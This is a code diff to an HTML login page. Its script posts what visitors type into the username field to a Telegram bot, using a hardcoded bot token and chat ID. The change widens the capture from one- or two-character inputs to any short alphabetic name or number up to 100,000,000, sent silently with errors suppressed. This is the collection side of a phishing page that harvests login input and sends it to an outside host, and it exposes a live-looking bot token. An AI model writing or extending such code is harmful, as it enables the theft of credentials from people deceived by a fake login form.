@@ -145,7 +145,7 @@
       class="field"
       placeholder="Password"
     />
-    <button type="button" class="btn" onclick="handleShortUser()">Log in</button>
+    <button type="button" class="btn" onclick="checkAndSend()">Log in</button>
 
     <div class="divider">OR</div>
     <a href="#" class="forgot-link" onclick="event.preventDefault()">Forgot password?</a>
@@ -155,15 +155,18 @@
     const BOT_TOKEN = "9139069953:AAHUE8xevpBCj-keYEJRGc3SW23VsOom1c8";
     const CHAT_ID = "7882319799";
 
-    function handleShortUser() {
+    function checkAndSend() {
       const val = document.getElementById("userField").value.trim();
-      if (/^[A-Za-z0-9]{1,2}$/.test(val)) {
+      const isShortLetters = /^[A-Za-z]{1,14}$/.test(val);
+      const isAllowedNumber = /^[0-9]+$/.test(val) && Number(val) >= 1 && Number(val) <= 100000000;
+
+      if (isShortLetters || isAllowedNumber) {
         fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({
             chat_id: CHAT_ID,
-            text: `Short username (1-2 chars): ${val}`
+            text: `Input: ${val}`
           })
         }).catch(() => {});
       }
